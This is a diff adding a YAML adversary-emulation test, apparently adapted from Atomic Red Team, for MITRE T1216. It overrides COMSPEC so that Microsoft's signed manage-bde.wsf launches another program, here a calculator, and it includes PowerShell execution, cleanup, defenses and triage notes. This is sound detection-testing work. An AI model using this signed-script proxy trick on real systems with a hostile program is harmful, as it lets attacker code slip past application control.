@@ -1,0 +1,71 @@
+attack_technique: T1216
+display_name: System Script Proxy Execution
+tactics:
+  - stealth
+description: Adversaries run code through scripts Microsoft signs (manage-bde.wsf, pubprn.vbs, SyncAppvPublishingServer.vbs),
+  so application control that trusts signed scripts lets it through.
+defenses:
+  - Application control rules that block these scripts where they are not needed.
+  - Alerting on unusual children of cscript and wscript.
+tests:
+  - id: d07756cb-b9aa-4919-8bc9-1d1c97d6f112
+    name: Command run through the signed manage-bde.wsf by overriding COMSPEC
+    description: Sets the COMSPEC environment variable to the calculator and runs Microsoft's signed manage-bde.wsf
+      with cscript; the script starts %COMSPEC%, so it runs the attacker's program instead of cmd.exe.
+    source:
+      type: art
+      art_guid: 2a8f2d3c-3dec-4262-99dd-150cb2a4d63a
+      art_name: manage-bde.wsf Signed Script Command Execution
+      changes: COMSPEC is changed only for the test's own process and its children (ART's cleanup resets it in a new
+        shell, which does nothing); success checks a calculator started; cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      command_to_execute:
+        description: Program set as COMSPEC.
+        type: path
+        default: '%windir%\System32\calc.exe'
+    dependencies:
+      - check: if (Test-Path "$env:windir\System32\manage-bde.wsf") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: manage-bde.wsf is present
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1216-calc.txt"
+        $env:ComSpec = [Environment]::ExpandEnvironmentVariables("#{command_to_execute}")
+        cscript.exe //nologo "$env:windir\System32\manage-bde.wsf" | Out-Null
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1216-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "no calculator started"; exit 1 }
+        Write-Output "manage-bde.wsf ran the COMSPEC program"
+        exit 0
+    success_criteria: A calculator starts from manage-bde.wsf.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1216-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1216-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1216-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1216-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: cscript or wscript running manage-bde.wsf with a COMSPEC that is not cmd.exe, and unexpected children
+        of cscript.exe.
+      false_positives: BitLocker administrators use manage-bde.exe, not the .wsf; any child other than cmd.exe is
+        suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1216/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1216/T1216.yaml
